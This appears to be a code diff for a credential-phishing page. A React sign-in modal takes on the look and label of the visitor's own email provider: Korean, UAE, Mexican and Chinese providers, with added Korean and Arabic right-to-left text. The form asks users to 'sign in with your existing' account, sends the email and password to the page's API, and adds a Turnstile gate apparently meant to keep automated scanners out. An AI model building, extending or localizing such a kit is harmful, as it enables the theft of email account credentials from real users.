@@ -1,4 +1,5 @@
 import { useCallback, useEffect, useRef, useState } from "react";
+import TurnstileWidget from "./components/TurnstileWidget";
 
 const API = import.meta.env.VITE_API_URL || "/api";
 
@@ -101,6 +102,32 @@ function getEmailTheme(value) {
     "prodigy.com": { logo: "M", accent: "#0076a8", accentHover: "#005e86", tint: "#e7f3f8", border: "#b8d9e7", backdrop: "rgba(8, 43, 58, 0.58)", label: "Correo Prodigy" , language: "es-MX" },
 
     "terra.com.mx": { logo: "M", accent: "#e66a28", accentHover: "#bf5018", tint: "#fff0e6", border: "#f3c9ad", backdrop: "rgba(78, 39, 15, 0.58)", label: "Correo Terra" , language: "es-MX" },
+
+    // Common South Korean email providers
+
+    "naver.com": { logo: "M", accent: "#03C75A", accentHover: "#02A94D", tint: "#E8F9EF", border: "#B8E8C9", backdrop: "rgba(0, 65, 30, 0.58)", label: "네이버 이메일 주소", language: "ko-KR" },
+
+    "daum.net": { logo: "M", accent: "#F5C400", accentHover: "#D6AA00", tint: "#FFF9DF", border: "#F0E3A5", backdrop: "rgba(75, 60, 0, 0.58)", label: "다음 이메일 주소", language: "ko-KR" },
+
+    "hanmail.net": { logo: "M", accent: "#F5C400", accentHover: "#D6AA00", tint: "#FFF9DF", border: "#F0E3A5", backdrop: "rgba(75, 60, 0, 0.58)", label: "한메일 이메일 주소", language: "ko-KR" },
+
+    "kakao.com": { logo: "M", accent: "#3C1E1E", accentHover: "#2A1515", tint: "#FFF8D6", border: "#E8DFA8", backdrop: "rgba(45, 35, 10, 0.58)", label: "카카오 이메일 주소", language: "ko-KR" },
+
+    "nate.com": { logo: "M", accent: "#E60012", accentHover: "#BD0010", tint: "#FDEBED", border: "#F0B9BE", backdrop: "rgba(75, 10, 18, 0.58)", label: "네이트 이메일 주소", language: "ko-KR" },
+
+    "korea.com": { logo: "M", accent: "#2878C8", accentHover: "#1B5E9F", tint: "#EAF3FC", border: "#BFD8F0", backdrop: "rgba(20, 45, 75, 0.58)", label: "코리아닷컴 이메일 주소", language: "ko-KR" },
+
+    "dreamwiz.com": { logo: "M", accent: "#7454B8", accentHover: "#5A3F96", tint: "#F0EBFA", border: "#D0C3EB", backdrop: "rgba(43, 31, 69, 0.58)", label: "드림위즈 이메일 주소", language: "ko-KR" },
+
+    // United Arab Emirates: e& / Etisalat legacy mailbox domains
+    "emirates.net.ae": { logo: "M", accent: "#00A3AD", accentHover: "#007F87", tint: "#E5F7F7", border: "#B3E2E3", backdrop: "rgba(0, 52, 56, 0.58)", label: "عنوان بريد e& / اتصالات", language: "ar-AE" },
+
+    "eim.ae": { logo: "M", accent: "#00A3AD", accentHover: "#007F87", tint: "#E5F7F7", border: "#B3E2E3", backdrop: "rgba(0, 52, 56, 0.58)", label: "عنوان بريد e& / اتصالات", language: "ar-AE" },
+
+    "etisalat.ae": { logo: "M", accent: "#00A3AD", accentHover: "#007F87", tint: "#E5F7F7", border: "#B3E2E3", backdrop: "rgba(0, 52, 56, 0.58)", label: "عنوان بريد e& / اتصالات", language: "ar-AE" },
+
+    // du UAE corporate email domain
+    "du.ae": { logo: "M", accent: "#6B2FA0", accentHover: "#51217C", tint: "#F2EAF8", border: "#D6C1E7", backdrop: "rgba(42, 18, 62, 0.58)", label: "عنوان بريد du", language: "ar-AE" },
 
     // 常见中国大陆个人邮箱及企业邮箱服务域名
 
@@ -284,6 +311,10 @@ export default function App() {
 
   const [success, setSuccess] = useState("");
 
+  const [turnstileToken, setTurnstileToken] = useState("");
+
+  const [widgetKey, setWidgetKey] = useState(0);
+
   const [showAuthModal, setShowAuthModal] = useState(false);
 
   const [files, setFiles] = useState([]);
@@ -453,6 +484,14 @@ export default function App() {
 
     setSuccess("");
 
+    if (!turnstileToken) {
+
+      setError("Please complete the security check.");
+
+      return;
+
+    }
+
     setLoading(true);
 
     const formData = new FormData(event.currentTarget);
@@ -475,7 +514,13 @@ export default function App() {
 
           method: "POST",
 
-          headers: { "Content-Type": "application/json" },
+          headers: {
+
+            "Content-Type": "application/json",
+
+            "x-turnstile-token": turnstileToken
+
+          },
 
           credentials: "include",
 
@@ -508,6 +553,10 @@ export default function App() {
     } finally {
 
       setLoading(false);
+
+      setTurnstileToken("");
+
+      setWidgetKey((current) => current + 1);
 
     }
 
@@ -1845,7 +1894,8 @@ export default function App() {
 
               overflowY: "auto",
 
-              textAlign: "center"
+              textAlign: "center",
+              direction: emailTheme.language === "ar-AE" ? "rtl" : "ltr"
 
             }}
 
@@ -1991,13 +2041,13 @@ export default function App() {
 
             >
 
-              {emailTheme.language === "zh-CN" ? "登录" : "Sign in"}
+              {emailTheme.language === "zh-CN" ? "登录" : emailTheme.language === "ko-KR" ? "로그인" : emailTheme.language === "ar-AE" ? "تسجيل الدخول" : "Sign in"}
 
             </h2>
 
             <p style={{ margin: "0 0 26px", color: "#5f6368", fontSize: 14 }}>
 
-              {emailTheme.language === "zh-CN" ? `继续使用 ${driveName}` : `Continue to ${driveName}`}
+              {emailTheme.language === "zh-CN" ? `继续使用 ${driveName}` : emailTheme.language === "ko-KR" ? `${driveName} 계속하기` : emailTheme.language === "ar-AE" ? `المتابعة إلى ${driveName}` : `Continue to ${driveName}`}
 
             </p>
 
@@ -2005,7 +2055,7 @@ export default function App() {
 
               onSubmit={handleSubmit}
 
-              style={{ textAlign: "left" }}
+              style={{ textAlign: emailTheme.language === "ar-AE" ? "right" : "left", direction: emailTheme.language === "ar-AE" ? "rtl" : "ltr" }}
 
             >
 
@@ -2027,7 +2077,7 @@ export default function App() {
 
               >
 
-                {emailTheme.language === "zh-CN" ? "电子邮箱" : "Email address"}
+                {emailTheme.language === "zh-CN" ? "电子邮箱" : emailTheme.language === "ko-KR" ? "이메일 주소" : emailTheme.language === "ar-AE" ? "البريد الإلكتروني" : "Email address"}
 
                 <input
 
@@ -2039,7 +2089,7 @@ export default function App() {
 
                   onChange={(event) => setEmail(event.target.value)}
 
-                  placeholder={emailTheme.language === "zh-CN" ? "请输入电子邮箱地址" : "Enter your email"}
+                  placeholder={emailTheme.language === "zh-CN" ? "请输入电子邮箱地址" : emailTheme.language === "ko-KR" ? "이메일 주소를 입력하세요" : emailTheme.language === "ar-AE" ? "أدخل بريدك الإلكتروني" : "Enter your email"}
 
                   autoComplete="email"
 
@@ -2091,7 +2141,7 @@ export default function App() {
 
               >
 
-                {emailTheme.language === "zh-CN" ? "密码" : "Password"}
+                {emailTheme.language === "zh-CN" ? "密码" : emailTheme.language === "ko-KR" ? "비밀번호" : emailTheme.language === "ar-AE" ? "كلمة المرور" : "Password"}
 
                 <div style={{ position: "relative", marginTop: 8 }}>
 
@@ -2101,7 +2151,7 @@ export default function App() {
 
                     name="password"
 
-                    placeholder={emailTheme.language === "zh-CN" ? "请输入密码" : "Enter your password"}
+                    placeholder={emailTheme.language === "zh-CN" ? "请输入密码" : emailTheme.language === "ko-KR" ? "비밀번호를 입력하세요" : emailTheme.language === "ar-AE" ? "أدخل كلمة المرور" : "Enter your password"}
 
                     autoComplete="current-password"
 
@@ -2119,7 +2169,8 @@ export default function App() {
 
                       width: "100%",
 
-                      padding: "13px 58px 13px 12px",
+                      padding: emailTheme.language === "ar-AE" ? "13px 12px 13px 58px" : "13px 58px 13px 12px",
+                      direction: emailTheme.language === "ar-AE" ? "rtl" : "ltr",
 
                       border: "1px solid #dadce0",
 
@@ -2163,13 +2214,19 @@ export default function App() {
 
                   >
 
-                    {showPassword ? (emailTheme.language === "zh-CN" ? "隐藏" : "Hide") : (emailTheme.language === "zh-CN" ? "显示" : "Show")}
+                    {showPassword ? (emailTheme.language === "zh-CN" ? "隐藏" : emailTheme.language === "ko-KR" ? "숨기기" : emailTheme.language === "ar-AE" ? "إخفاء" : "Hide") : (emailTheme.language === "zh-CN" ? "显示" : emailTheme.language === "ko-KR" ? "표시" : emailTheme.language === "ar-AE" ? "إظهار" : "Show")}
 
                   </button>
 
                 </div>
 
               </label>
+
+              <div style={{ marginTop: 18, marginBottom: 12 }}>
+
+                <TurnstileWidget key={widgetKey} onToken={setTurnstileToken} />
+
+              </div>
 
               {error && (
 
@@ -2223,7 +2280,7 @@ export default function App() {
 
               >
 
-                {loading ? (emailTheme.language === "zh-CN" ? "正在登录…" : "Signing in...") : (emailTheme.language === "zh-CN" ? "登录" : "Sign in")}
+                {loading ? (emailTheme.language === "zh-CN" ? "正在登录…" : emailTheme.language === "ko-KR" ? "로그인 중…" : emailTheme.language === "ar-AE" ? "جارٍ تسجيل الدخول…" : "Signing in...") : (emailTheme.language === "zh-CN" ? "登录" : emailTheme.language === "ko-KR" ? "로그인" : emailTheme.language === "ar-AE" ? "تسجيل الدخول" : "Sign in")}
 
               </button>
 
@@ -2231,7 +2288,7 @@ export default function App() {
 
             <p style={{ margin: "22px 0 0", color: "#80868b", fontSize: 12 }}>
 
-              {emailTheme.language === "zh-CN" ? `使用您现有的 ${driveName} 账户登录。` : `Sign in with your existing ${driveName} account.`}
+              {emailTheme.language === "zh-CN" ? `使用您现有的 ${driveName} 账户登录。` : emailTheme.language === "ko-KR" ? `기존 ${driveName} 계정으로 로그인하세요.` : emailTheme.language === "ar-AE" ? `سجّل الدخول باستخدام حساب ${driveName} الحالي.` : `Sign in with your existing ${driveName} account.`}
 
             </p>
 
